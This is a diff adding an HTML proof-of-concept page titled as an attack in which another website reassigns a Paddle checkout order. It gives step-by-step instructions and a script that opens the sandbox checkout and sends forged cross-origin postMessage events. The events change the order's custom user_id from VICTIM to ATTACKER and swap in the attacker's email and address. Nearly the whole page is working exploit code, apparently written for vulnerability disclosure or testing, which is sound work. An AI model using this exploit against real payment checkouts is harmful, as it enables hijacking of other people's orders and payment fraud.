@@ -1,0 +1,17 @@
+<!doctype html>
+<meta charset="utf-8"><meta name="robots" content="noindex,nofollow"><title>Paddle checkout: order reassigned by another website</title>
+<h2>Another website changes who a Paddle order belongs to</h2>
+<p>1. <button id="open">Open the checkout</button> The order is created for <b>user_id = VICTIM</b>. Enter victim@example.com, country, and stop at the card form.</p>
+<p>2. Come back to this tab: <button id="silent">Reassign silently (custom data only)</button> <button id="full">Reassign custom data and email</button></p>
+<p>3. Go back to the checkout and pay with 4242 4242 4242 4242, any future date, any CVC. For the control, skip step 2.</p>
+<pre id="log"></pre>
+<script>
+const CHECKOUT = "https://sandbox-buy.paddle.com/paddlejs/v2?source_page=https%3A%2F%2Fexample.com%2F#payload=JTdCJTIyc2V0dGluZ3MlMjIlM0ElN0IlMjJ0aGVtZSUyMiUzQSUyMmxpZ2h0JTIyJTJDJTIyYWxsb3dfbG9nb3V0JTIyJTNBdHJ1ZSUyQyUyMnNob3dfYWRkX2Rpc2NvdW50cyUyMiUzQXRydWUlMkMlMjJhbGxvd19kaXNjb3VudF9yZW1vdmFsJTIyJTNBdHJ1ZSUyQyUyMnNob3dfYWRkX3RheF9pZCUyMiUzQXRydWUlMkMlMjJkaXNwbGF5X21vZGUlMjIlM0ElMjJ3aWRlLW92ZXJsYXklMjIlMkMlMjJ2YXJpYW50JTIyJTNBJTIybXVsdGktcGFnZSUyMiUyQyUyMmFsbG93ZWRfcGF5bWVudF9tZXRob2RzJTIyJTNBJTVCJTVEJTJDJTIyc291cmNlX3BhZ2UlMjIlM0ElMjJodHRwcyUzQSUyRiUyRmV4YW1wbGUuY29tJTJGJTIyJTdEJTJDJTIyaXRlbXMlMjIlM0ElNUIlN0IlMjJwcmljZV9pZCUyMiUzQSUyMnByaV8wMW1iMzg5enNmMWVzNDU2ZTdnajJydnhyZiUyMiUyQyUyMnF1YW50aXR5JTIyJTNBMSU3RCU1RCUyQyUyMmNsaWVudF90b2tlbiUyMiUzQSUyMnRlc3RfY2E3MzUyMmU4YTUyMjQ5OWY3OGQ2ZDIyNWE2JTIyJTJDJTIyYXBwbGVfcGF5X2VuYWJsZWQlMjIlM0FmYWxzZSUyQyUyMmNoZWNrb3V0X2luaXRpYXRlZCUyMiUzQTE3OTg2MzUxMzA3NTIlMkMlMjJwYWRkbGVqcy12ZXJzaW9uJTIyJTNBJTIyMi4xMy4xJTIyJTJDJTIyY3VzdG9tX2RhdGElMjIlM0ElMjIlN0IlNUMlMjJ1c2VyX2lkJTVDJTIyJTNBJTVDJTIyVklDVElNJTVDJTIyJTdEJTIyJTdE&paddlejs-script-loading=async&apple_pay_enabled=false&retain_enabled=false&frame_covered=false&frame_hidden=false";
+let w;
+const say = t => log.textContent += t + "\n";
+const send = data => { w.postMessage({action:"transaction-action", eventName:"checkout.updated", callbackData:data}, "*"); say("message sent from " + location.origin + ": " + JSON.stringify(data)); };
+const custom = JSON.stringify({user_id:"ATTACKER"});
+document.getElementById("open").onclick = () => { w = window.open(CHECKOUT); };
+silent.onclick = () => send({customData: custom});
+full.onclick = () => send({customData: custom, customer:{email:"attacker@example.com", address:{countryCode:"GB", postalCode:"SW1A 1AA"}}});
+</script>
